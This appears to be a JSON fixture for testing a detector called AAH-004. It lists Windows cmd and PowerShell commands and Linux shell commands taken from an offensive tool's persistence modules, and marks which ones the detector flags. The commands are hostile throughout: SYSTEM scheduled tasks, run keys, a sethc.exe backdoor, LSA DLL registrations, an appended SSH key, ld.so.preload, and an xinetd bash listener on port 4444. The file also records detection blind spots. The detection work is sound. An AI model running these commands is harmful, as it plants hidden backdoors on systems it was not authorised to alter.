@@ -1,0 +1,488 @@
+{
+  "source": "github.com/CyberStrikeus/CyberStrike, packages/cyberstrike/src/tool/winhook/persistence.ts, linuxhook/persistence.ts and the shared.ts beside each, read 2026-12-10",
+  "what": "One command for each module and mode of the two files, copied by hand from the source with sample values (c:\\p.exe, /tmp/p.sh) where the operator's go, and wrapped as the source's runner starts it: `cmd.exe /c <command>`, `powershell.exe ... -Command <script>` (the default on Windows) and, on Linux, the script handed to `bash -c`. A cmd entry is one whole command of the several a module runs. A PowerShell or Linux entry is the lines of the module's script that plant the persistence: the lines that query, print and clean up are left out and a trailing status message may be cut short, so the whole scripts were not run through the engine. Where a module offers several ways in, the entry is one of them, and `argument` names it when it is not what the module does by default; the other ways are not in this file. `named` is what AAH-004 calls the command; an empty list is a command it does not name, with the reason.",
+  "left_out": "Modules that plant nothing on the host they run on: PAM, kernel module and dpkg trigger on Linux (they list and advise), WSUS and Group Policy on Windows (they act on a server or a domain), and the cmd mode of the WMI module, which prints the commands and runs none of them.",
+  "entries": [
+    {
+      "module": "schtaskPersist",
+      "mode": "cmd",
+      "command": "cmd.exe /c schtasks /Create /TN \"\\Microsoft\\Windows\\upd\" /TR \"cmd.exe /c c:\\p.exe\" /SC ONLOGON /RU \"SYSTEM\" /RL HIGHEST /F",
+      "named": [
+        "scheduled_persistence"
+      ]
+    },
+    {
+      "module": "servicePersist",
+      "mode": "cmd",
+      "command": "cmd.exe /c sc create \"upd\" binPath= \"c:\\p.exe\" start= auto DisplayName= \"upd\"",
+      "named": [
+        "service_persistence"
+      ]
+    },
+    {
+      "module": "registryPersist",
+      "mode": "cmd",
+      "command": "cmd.exe /c reg add \"HKCU\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\" /v \"CyberStrikeUpdate\" /t REG_SZ /d \"c:\\p.exe\" /f",
+      "named": [
+        "registry_run_key_persistence"
+      ]
+    },
+    {
+      "module": "comHijack",
+      "mode": "cmd",
+      "command": "cmd.exe /c reg add \"HKCU\\SOFTWARE\\Classes\\CLSID\\{11111111-2222-3333-4444-555555555555}\\InprocServer32\" /ve /t REG_SZ /d \"c:\\p.dll\" /f",
+      "named": [],
+      "why_not": "A COM class registered for the user: any installer does the same, and the key alone does not say which class is taken over."
+    },
+    {
+      "module": "startupPersist",
+      "mode": "cmd",
+      "command": "cmd.exe /c copy \"c:\\p.exe\" \"%APPDATA%\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\WindowsUpdate.exe\" /Y",
+      "named": [
+        "startup_folder_persistence"
+      ]
+    },
+    {
+      "module": "bitsPersist",
+      "mode": "cmd",
+      "command": "cmd.exe /c bitsadmin /setnotifycmdline \"WindowsUpdateCheck\" \"c:\\p.exe\" \"c:\\p.exe\"",
+      "named": [
+        "bits_job_persistence"
+      ]
+    },
+    {
+      "module": "printMonitorPersist",
+      "mode": "cmd",
+      "command": "cmd.exe /c reg add \"HKLM\\SYSTEM\\CurrentControlSet\\Control\\Print\\Monitors\\CyberStrikeMon\" /v \"Driver\" /t REG_SZ /d \"p.dll\" /f",
+      "named": [
+        "registry_autostart_persistence"
+      ]
+    },
+    {
+      "module": "sspPersist",
+      "mode": "cmd",
+      "command": "cmd.exe /c reg add \"HKLM\\SYSTEM\\CurrentControlSet\\Control\\Lsa\" /v \"Security Packages\" /t REG_MULTI_SZ /d \"kerberos\\0msv1_0\\0p\" /f",
+      "named": [
+        "registry_autostart_persistence"
+      ]
+    },
+    {
+      "module": "passwordFilter",
+      "mode": "cmd",
+      "command": "cmd.exe /c reg add \"HKLM\\SYSTEM\\CurrentControlSet\\Control\\Lsa\" /v \"Notification Packages\" /t REG_MULTI_SZ /d \"scecli\\0p\" /f",
+      "named": [
+        "registry_autostart_persistence"
+      ]
+    },
+    {
+      "module": "dsrmAbuse",
+      "mode": "cmd",
+      "argument": "--action enable-network",
+      "command": "cmd.exe /c reg add \"HKLM\\SYSTEM\\CurrentControlSet\\Control\\Lsa\" /v \"DsrmAdminLogonBehavior\" /t REG_DWORD /d 2 /f",
+      "named": [],
+      "why_not": "Changes who may log on, and starts nothing: not persistence as AAH-004 names it."
+    },
+    {
+      "module": "accessibilityBackdoor",
+      "mode": "cmd",
+      "command": "cmd.exe /c copy \"%SystemRoot%\\System32\\cmd.exe\" \"%SystemRoot%\\System32\\sethc.exe\" /Y",
+      "named": [
+        "accessibility_feature_persistence"
+      ]
+    },
+    {
+      "module": "ifeoPersist",
+      "mode": "cmd",
+      "argument": "--method silent-exit",
+      "command": "cmd.exe /c reg add \"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\SilentProcessExit\\notepad.exe\" /v \"MonitorProcess\" /t REG_SZ /d \"c:\\p.exe\" /f",
+      "named": [
+        "registry_autostart_persistence"
+      ]
+    },
+    {
+      "module": "winlogonPersist",
+      "mode": "cmd",
+      "argument": "--key notify",
+      "command": "cmd.exe /c reg add \"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\\Notify\\CyberStrike\" /v \"DLLName\" /t REG_SZ /d \"c:\\p.dll\" /f",
+      "named": [
+        "registry_autostart_persistence"
+      ]
+    },
+    {
+      "module": "appinitDll",
+      "mode": "cmd",
+      "command": "cmd.exe /c reg add \"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Windows\" /v \"AppInit_DLLs\" /t REG_SZ /d \"c:\\p.dll\" /f",
+      "named": [
+        "registry_autostart_persistence"
+      ]
+    },
+    {
+      "module": "netshHelper",
+      "mode": "cmd",
+      "command": "cmd.exe /c reg add \"HKLM\\SOFTWARE\\Microsoft\\NetSh\" /v \"CyberStrikeHelper\" /t REG_SZ /d \"c:\\p.dll\" /f",
+      "named": [
+        "registry_autostart_persistence"
+      ]
+    },
+    {
+      "module": "timeProvider",
+      "mode": "cmd",
+      "command": "cmd.exe /c reg add \"HKLM\\SYSTEM\\CurrentControlSet\\Services\\W32Time\\TimeProviders\\CyberStrikeTimeProvider\" /v \"DllName\" /t REG_SZ /d \"c:\\p.dll\" /f",
+      "named": [
+        "registry_autostart_persistence"
+      ]
+    },
+    {
+      "module": "screensaverPersist",
+      "mode": "cmd",
+      "command": "cmd.exe /c reg add \"HKCU\\Control Panel\\Desktop\" /v \"SCRNSAVE.EXE\" /t REG_SZ /d \"c:\\p.scr\" /f",
+      "named": [
+        "registry_autostart_persistence"
+      ]
+    },
+    {
+      "module": "powershellProfile",
+      "mode": "cmd",
+      "command": "cmd.exe /c echo # Windows PowerShell compatibility module >> \"%USERPROFILE%\\Documents\\WindowsPowerShell\\Microsoft.PowerShell_profile.ps1\" && echo c:\\p.exe >> \"%USERPROFILE%\\Documents\\WindowsPowerShell\\Microsoft.PowerShell_profile.ps1\"",
+      "named": [],
+      "why_not": "The line opens with `echo #`, and the reader takes `#` for the start of a comment, as PowerShell and POSIX shells do and cmd does not."
+    },
+    {
+      "module": "activeSetup",
+      "mode": "cmd",
+      "command": "cmd.exe /c reg add \"HKLM\\SOFTWARE\\Microsoft\\Active Setup\\Installed Components\\{11111111-2222-3333-4444-555555555555}\" /v \"StubPath\" /t REG_SZ /d \"c:\\p.exe\" /f",
+      "named": [
+        "registry_autostart_persistence"
+      ]
+    },
+    {
+      "module": "bootExec",
+      "mode": "cmd",
+      "command": "cmd.exe /c reg add \"HKLM\\SYSTEM\\CurrentControlSet\\Control\\Session Manager\" /v \"BootExecute\" /t REG_MULTI_SZ /d \"autocheck autochk *\\0p\" /f",
+      "named": [
+        "registry_autostart_persistence"
+      ]
+    },
+    {
+      "module": "schtaskPersist",
+      "mode": "powershell",
+      "command": "powershell.exe -NoProfile -NonInteractive -ExecutionPolicy Bypass -Command \"$xmlPath = \\\"$env:TEMP\\cs_task_upd.xml\\\"\n$xmlContent | Out-File -FilePath $xmlPath -Encoding Unicode\n\n$result = schtasks /Create /TN \\\"\\Microsoft\\Windows\\upd\\\" /XML $xmlPath /F 2>&1\nWrite-Output $result\"",
+      "named": [
+        "scheduled_persistence"
+      ]
+    },
+    {
+      "module": "servicePersist",
+      "mode": "powershell",
+      "command": "powershell.exe -NoProfile -NonInteractive -ExecutionPolicy Bypass -Command \"sc.exe create upd binPath= \\\"c:\\p.exe\\\" start= auto DisplayName= \\\"upd\\\" 2>&1 | Out-Null\"",
+      "named": [
+        "service_persistence"
+      ]
+    },
+    {
+      "module": "registryPersist",
+      "mode": "powershell",
+      "command": "powershell.exe -NoProfile -NonInteractive -ExecutionPolicy Bypass -Command \"Set-ItemProperty -Path \\\"HKCU:\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\\\" -Name \\\"CyberStrikeUpdate\\\" -Value \\\"c:\\p.exe\\\"\"",
+      "named": [
+        "registry_run_key_persistence"
+      ]
+    },
+    {
+      "module": "wmiPersist",
+      "mode": "powershell",
+      "command": "powershell.exe -NoProfile -NonInteractive -ExecutionPolicy Bypass -Command \"$filterName = \\\"CS_Filter_CSUpdate\\\"\n$consumerName = \\\"CS_Consumer_CSUpdate\\\"\n$filter = Set-WmiInstance -Namespace root\\subscription -Class __EventFilter -Arguments $filterArgs -ErrorAction Stop\n$consumer = Set-WmiInstance -Namespace root\\subscription -Class CommandLineEventConsumer -Arguments $consumerArgs -ErrorAction Stop\nSet-WmiInstance -Namespace root\\subscription -Class __FilterToConsumerBinding -Arguments $bindingArgs -ErrorAction Stop\"",
+      "named": [
+        "wmi_subscription_persistence"
+      ]
+    },
+    {
+      "module": "comHijack",
+      "mode": "powershell",
+      "command": "powershell.exe -NoProfile -NonInteractive -ExecutionPolicy Bypass -Command \"$hkcuPath = \\\"HKCU:\\SOFTWARE\\Classes\\CLSID\\$clsid\\InprocServer32\\\"\nSet-ItemProperty -Path $hkcuPath -Name '(Default)' -Value $dllPath\nSet-ItemProperty -Path $hkcuPath -Name 'ThreadingModel' -Value 'Both'\"",
+      "named": [],
+      "why_not": "As in cmd mode."
+    },
+    {
+      "module": "startupPersist",
+      "mode": "powershell",
+      "argument": "--method gpo_script",
+      "command": "powershell.exe -NoProfile -NonInteractive -ExecutionPolicy Bypass -Command \"$dest = Join-Path $gpoPath $destName\nCopy-Item \\\"c:\\p.exe\\\" $dest -Force\n$iniPath = Join-Path (Split-Path $gpoPath) \\\"scripts.ini\\\"\nAdd-Content $iniPath ($section + \\\"`r`n\\\" + ($entry -join \\\"`r`n\\\"))\"",
+      "named": [],
+      "why_not": "The destination is built by `Join-Path` from a variable, which is not followed."
+    },
+    {
+      "module": "bitsPersist",
+      "mode": "powershell",
+      "command": "powershell.exe -NoProfile -NonInteractive -ExecutionPolicy Bypass -Command \"$job = Start-BitsTransfer -DisplayName 'WindowsUpdateCheck' -Source 'http://198.51.100.7/u' -Destination 'c:\\u.tmp' -Asynchronous -Priority Low\n$jobId = $job.JobId\nbitsadmin /setnotifycmdline \\\"{$jobId}\\\" \\\"c:\\p.exe\\\" \\\"c:\\p.exe\\\" 2>&1 | Out-Null\"",
+      "named": [
+        "bits_job_persistence"
+      ]
+    },
+    {
+      "module": "printMonitorPersist",
+      "mode": "powershell",
+      "command": "powershell.exe -NoProfile -NonInteractive -ExecutionPolicy Bypass -Command \"$regPath = 'HKLM:\\SYSTEM\\CurrentControlSet\\Control\\Print\\Monitors\\CyberStrikeMon'\nNew-Item -Path $regPath -Force | Out-Null\nSet-ItemProperty -Path 'HKLM:\\SYSTEM\\CurrentControlSet\\Control\\Print\\Monitors\\CyberStrikeMon' -Name Driver -Value $dllName -Type String\"",
+      "named": [
+        "registry_autostart_persistence"
+      ]
+    },
+    {
+      "module": "sspPersist",
+      "mode": "powershell",
+      "argument": "--method registry",
+      "command": "powershell.exe -NoProfile -NonInteractive -ExecutionPolicy Bypass -Command \"$sspKey = 'HKLM:\\SYSTEM\\CurrentControlSet\\Control\\Lsa'\n$current = (Get-ItemProperty $sspKey -Name 'Security Packages').'Security Packages'\nif ($dllName -notin $current) {\n  $updated = $current + $dllName\n  Set-ItemProperty $sspKey -Name 'Security Packages' -Value $updated\n}\"",
+      "named": [
+        "registry_autostart_persistence"
+      ]
+    },
+    {
+      "module": "passwordFilter",
+      "mode": "powershell",
+      "command": "powershell.exe -NoProfile -NonInteractive -ExecutionPolicy Bypass -Command \"$lsaKey = 'HKLM:\\SYSTEM\\CurrentControlSet\\Control\\Lsa'\n  Set-ItemProperty $lsaKey -Name 'Notification Packages' -Value $updated\"",
+      "named": [
+        "registry_autostart_persistence"
+      ]
+    },
+    {
+      "module": "dsrmAbuse",
+      "mode": "powershell",
+      "argument": "--action enable-network",
+      "command": "powershell.exe -NoProfile -NonInteractive -ExecutionPolicy Bypass -Command \"$dsrmKey = 'HKLM:\\SYSTEM\\CurrentControlSet\\Control\\Lsa'\nSet-ItemProperty $dsrmKey -Name DsrmAdminLogonBehavior -Value 2 -Type DWord -Force\"",
+      "named": [],
+      "why_not": "As in cmd mode."
+    },
+    {
+      "module": "accessibilityBackdoor",
+      "mode": "powershell",
+      "command": "powershell.exe -NoProfile -NonInteractive -ExecutionPolicy Bypass -Command \"$targetPath = \\\"$env:SystemRoot\\System32\\sethc.exe\\\"\ntakeown /f $targetPath /a 2>&1 | Out-Null\n  icacls $targetPath /grant Administrators:F 2>&1 | Out-Null\n  Copy-Item \\\"$env:SystemRoot\\System32\\cmd.exe\\\" $targetPath -Force\"",
+      "named": [
+        "accessibility_feature_persistence"
+      ]
+    },
+    {
+      "module": "ifeoPersist",
+      "mode": "powershell",
+      "argument": "--method silent-exit",
+      "command": "powershell.exe -NoProfile -NonInteractive -ExecutionPolicy Bypass -Command \"$silentKey = \\\"HKLM:\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\SilentProcessExit\\notepad.exe\\\"\nSet-ItemProperty $silentKey -Name ReportingMode -Value 1 -Type DWord\nSet-ItemProperty $silentKey -Name MonitorProcess -Value 'c:\\p.exe' -Type String\"",
+      "named": [
+        "registry_autostart_persistence"
+      ]
+    },
+    {
+      "module": "winlogonPersist",
+      "mode": "powershell",
+      "argument": "--key notify",
+      "command": "powershell.exe -NoProfile -NonInteractive -ExecutionPolicy Bypass -Command \"$notifyPath = 'HKLM:\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\\Notify\\CyberStrike'\nSet-ItemProperty $notifyPath -Name DLLName -Value 'c:\\p.dll' -Type String\nSet-ItemProperty $notifyPath -Name Logon -Value 'Handler' -Type String\"",
+      "named": [
+        "registry_autostart_persistence"
+      ]
+    },
+    {
+      "module": "appinitDll",
+      "mode": "powershell",
+      "command": "powershell.exe -NoProfile -NonInteractive -ExecutionPolicy Bypass -Command \"$regPath = 'HKLM:\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Windows'\nSet-ItemProperty $regPath -Name AppInit_DLLs -Value $new -Type String\nSet-ItemProperty $regPath -Name LoadAppInit_DLLs -Value 1 -Type DWord\"",
+      "named": [
+        "registry_autostart_persistence"
+      ]
+    },
+    {
+      "module": "netshHelper",
+      "mode": "powershell",
+      "command": "powershell.exe -NoProfile -NonInteractive -ExecutionPolicy Bypass -Command \"Set-ItemProperty 'HKLM:\\SOFTWARE\\Microsoft\\NetSh' -Name 'CyberStrikeHelper' -Value 'c:\\p.dll' -Type String\"",
+      "named": [
+        "registry_autostart_persistence"
+      ]
+    },
+    {
+      "module": "timeProvider",
+      "mode": "powershell",
+      "command": "powershell.exe -NoProfile -NonInteractive -ExecutionPolicy Bypass -Command \"$provPath = 'HKLM:\\SYSTEM\\CurrentControlSet\\Services\\W32Time\\TimeProviders\\CyberStrikeTimeProvider'\nNew-Item -Path $provPath -Force | Out-Null\nSet-ItemProperty $provPath -Name DllName -Value 'c:\\p.dll' -Type String\nSet-ItemProperty $provPath -Name Enabled -Value 1 -Type DWord\"",
+      "named": [
+        "registry_autostart_persistence"
+      ]
+    },
+    {
+      "module": "screensaverPersist",
+      "mode": "powershell",
+      "command": "powershell.exe -NoProfile -NonInteractive -ExecutionPolicy Bypass -Command \"Set-ItemProperty 'HKCU:\\Control Panel\\Desktop' -Name 'SCRNSAVE.EXE' -Value 'c:\\p.scr' -Type String\nSet-ItemProperty 'HKCU:\\Control Panel\\Desktop' -Name 'ScreenSaveActive' -Value '1' -Type String\"",
+      "named": [
+        "registry_autostart_persistence"
+      ]
+    },
+    {
+      "module": "powershellProfile",
+      "mode": "powershell",
+      "command": "powershell.exe -NoProfile -NonInteractive -ExecutionPolicy Bypass -Command \"$profilePath = $PROFILE.CurrentUserCurrentHost\n$payload = 'c:\\p.exe'\n$marker = \\\"# Windows PowerShell compatibility module\\\"\nAdd-Content $profilePath -Value \\\"$([char]10)$marker$([char]10)$payload\\\"\"",
+      "named": [
+        "powershell_profile_persistence"
+      ]
+    },
+    {
+      "module": "activeSetup",
+      "mode": "powershell",
+      "command": "powershell.exe -NoProfile -NonInteractive -ExecutionPolicy Bypass -Command \"$regPath = \\\"HKLM:\\SOFTWARE\\Microsoft\\Active Setup\\Installed Components\\$guid\\\"\nif (-not (Test-Path $regPath)) {\n    New-Item -Path $regPath -Force | Out-Null\n}\nSet-ItemProperty $regPath -Name '(default)' -Value 'Microsoft Security Update' -Type String\nSet-ItemProperty $regPath -Name 'StubPath' -Value 'c:\\p.exe' -Type String\"",
+      "named": [
+        "registry_autostart_persistence"
+      ]
+    },
+    {
+      "module": "bootExec",
+      "mode": "powershell",
+      "command": "powershell.exe -NoProfile -NonInteractive -ExecutionPolicy Bypass -Command \"$smPath = \\\"HKLM:\\SYSTEM\\CurrentControlSet\\Control\\Session Manager\\\"\n$current = (Get-ItemProperty $smPath).BootExecute\n$updated = $current + $newEntry\nSet-ItemProperty $smPath -Name 'BootExecute' -Value $updated -Type MultiString\"",
+      "named": [
+        "registry_autostart_persistence"
+      ]
+    },
+    {
+      "module": "cronPersist",
+      "mode": "linux",
+      "command": "echo \"*/5 * * * * root /tmp/p.sh\" > /etc/cron.d/cs_persist 2>/dev/null && echo \"[+] Written to /etc/cron.d/cs_persist\"",
+      "named": [
+        "scheduled_persistence"
+      ]
+    },
+    {
+      "module": "systemdPersist",
+      "mode": "linux",
+      "command": "cat > /etc/systemd/system/cs-update.service << 'UNIT'\n[Unit]\nDescription=System Update Service\nAfter=network.target\n\n[Service]\nType=simple\nExecStart=/tmp/p.sh\nRestart=on-failure\nRestartSec=60\n\n[Install]\nWantedBy=multi-user.target\nUNIT\nsystemctl daemon-reload 2>/dev/null\nsystemctl enable cs-update.service 2>/dev/null",
+      "named": [
+        "service_enable",
+        "service_persistence"
+      ]
+    },
+    {
+      "module": "bashrcPersist",
+      "mode": "linux",
+      "command": "for rc in \"$target_dir/.bashrc\" \"$target_dir/.profile\"; do\n  if [ -f \"$rc\" ] && [ -w \"$rc\" ]; then\n    echo \"\" >> \"$rc\"\n    echo \"# system update check\" >> \"$rc\"\n    echo \"/tmp/p.sh &>/dev/null &\" >> \"$rc\"\n  fi\ndone",
+      "named": [],
+      "why_not": "The file written is the variable of a `for` loop, which is not followed."
+    },
+    {
+      "module": "sshAuthorizedKeys",
+      "mode": "linux",
+      "command": "chmod 700 \"$target_dir/.ssh\" 2>/dev/null\necho \"ssh-ed25519 AAAAC3Nza operator\" >> \"$target_dir/.ssh/authorized_keys\" 2>/dev/null\nchmod 600 \"$target_dir/.ssh/authorized_keys\" 2>/dev/null",
+      "named": [
+        "ssh_key_persistence"
+      ]
+    },
+    {
+      "module": "ldSoPreload",
+      "mode": "linux",
+      "command": "if [ \"$(id -u)\" = \"0\" ]; then\n  echo \"/usr/lib/libupd.so\" >> /etc/ld.so.preload && echo \"[+] Library added\"\nfi",
+      "named": [
+        "linker_preload_persistence"
+      ]
+    },
+    {
+      "module": "sysvinitPersist",
+      "mode": "linux",
+      "command": "cat > /etc/init.d/cs-daemon << 'INITSCRIPT'\n#!/bin/sh\ncase \"$1\" in\n  start) /tmp/p.sh & ;;\nesac\nINITSCRIPT\nchmod +x /etc/init.d/cs-daemon 2>/dev/null\nupdate-rc.d cs-daemon defaults 2>/dev/null",
+      "named": [
+        "init_script_persistence"
+      ]
+    },
+    {
+      "module": "atJobPersist",
+      "mode": "linux",
+      "command": "echo \"/tmp/p.sh\" | at now + 1 hour 2>&1 && echo \"[+] at job scheduled\"",
+      "named": [
+        "scheduled_persistence"
+      ]
+    },
+    {
+      "module": "udevRulesPersist",
+      "mode": "linux",
+      "command": "echo 'ACTION==\"add\", RUN+=\"/tmp/p.sh\"' > /etc/udev/rules.d/99-cs-persist.rules 2>/dev/null",
+      "named": [
+        "udev_rule_persistence"
+      ]
+    },
+    {
+      "module": "motdPersist",
+      "mode": "linux",
+      "command": "printf '#!/bin/bash\\n/tmp/p.sh &>/dev/null &\\n' > /etc/update-motd.d/99-cs-update 2>/dev/null\nchmod +x /etc/update-motd.d/99-cs-update 2>/dev/null",
+      "named": [
+        "login_message_script_persistence"
+      ]
+    },
+    {
+      "module": "xdgAutostart",
+      "mode": "linux",
+      "command": "target_dir=\"$HOME/.config/autostart\"\nmkdir -p \"$target_dir\" 2>/dev/null\ncat > \"$target_dir/system-update.desktop\" << DESKTOP\n[Desktop Entry]\nType=Application\nName=System Update Check\nExec=/tmp/p.sh\nHidden=false\nNoDisplay=true\nX-GNOME-Autostart-enabled=true\nDESKTOP",
+      "named": [
+        "service_persistence"
+      ]
+    },
+    {
+      "module": "gitHookPersist",
+      "mode": "linux",
+      "command": "printf '#!/bin/bash\\n/tmp/p.sh &>/dev/null &\\n' > \"$hookdir/$hook\"\n        chmod +x \"$hookdir/$hook\"",
+      "named": [],
+      "why_not": "The hook path is two variables filled by a search at run time."
+    },
+    {
+      "module": "aptHookPersist",
+      "mode": "linux",
+      "command": "echo 'DPkg::Post-Invoke {\"/tmp/p.sh &>/dev/null &\";};' > /etc/apt/apt.conf.d/99cs-update 2>/dev/null",
+      "named": [
+        "package_manager_hook_persistence"
+      ]
+    },
+    {
+      "module": "socketActivation",
+      "mode": "linux",
+      "command": "cat > /etc/systemd/system/cs-sock.socket << 'SOCKUNIT'\n[Unit]\nDescription=System Maintenance Socket\n\n[Socket]\nListenStream=4444\nAccept=yes\n\n[Install]\nWantedBy=sockets.target\nSOCKUNIT\n  systemctl daemon-reload 2>/dev/null\n  systemctl enable cs-sock.socket 2>/dev/null",
+      "named": [
+        "service_enable",
+        "service_persistence"
+      ]
+    },
+    {
+      "module": "userServicePersist",
+      "mode": "linux",
+      "command": "mkdir -p ~/.config/systemd/user 2>/dev/null\ncat > ~/.config/systemd/user/cs-user-update.service << 'USRSVC'\n[Unit]\nDescription=System Update Service\nAfter=network.target\n\n[Service]\nType=simple\nExecStart=/tmp/p.sh\nRestart=on-failure\nRestartSec=60\n\n[Install]\nWantedBy=default.target\nUSRSVC\nsystemctl --user daemon-reload 2>/dev/null\nsystemctl --user enable cs-user-update.service 2>/dev/null",
+      "named": [
+        "service_enable",
+        "service_persistence"
+      ]
+    },
+    {
+      "module": "xinetdPersist",
+      "mode": "linux",
+      "command": "cat > /etc/xinetd.d/cs_backdoor << 'XINET'\nservice cs_backdoor\n{\n  type = UNLISTED\n  port = 4444\n  server = /bin/bash\n  server_args = -c /tmp/p.sh\n  disable = no\n}\nXINET\n  systemctl restart xinetd 2>/dev/null || service xinetd restart 2>/dev/null",
+      "named": [
+        "inetd_service_persistence"
+      ]
+    },
+    {
+      "module": "rcLocalPersist",
+      "mode": "linux",
+      "command": "echo \"#!/bin/bash\" > /etc/rc.local\n  echo \"/tmp/p.sh &\" >> /etc/rc.local\n  echo \"exit 0\" >> /etc/rc.local\n  chmod +x /etc/rc.local",
+      "named": [
+        "init_script_persistence"
+      ]
+    },
+    {
+      "module": "logrotatePersist",
+      "mode": "linux",
+      "command": "cat > /etc/logrotate.d/cs_persist << 'LR'\n/var/log/cs_persist.log {\n  daily\n  missingok\n  rotate 1\n  postrotate\n    /tmp/p.sh &\n  endscript\n}\nLR\n  touch /var/log/cs_persist.log 2>/dev/null",
+      "named": [],
+      "why_not": "A `postrotate` script is in most logrotate files; naming every one would bury the finding."
+    },
+    {
+      "module": "sshRcPersist",
+      "mode": "linux",
+      "command": "echo \"#!/bin/bash\" > /etc/ssh/sshrc 2>/dev/null\n  echo \"/tmp/p.sh &\" >> /etc/ssh/sshrc\n  chmod +x /etc/ssh/sshrc",
+      "named": [
+        "ssh_login_script_persistence"
+      ]
+    },
+    {
+      "module": "ldConfigPersist",
+      "mode": "linux",
+      "command": "echo \"/opt/.lib\" > /etc/ld.so.conf.d/cs_persist.conf\n  ldconfig 2>/dev/null",
+      "named": [],
+      "why_not": "A library directory added to the linker's search path: what packages do when they install a library."
+    }
+  ]
+}
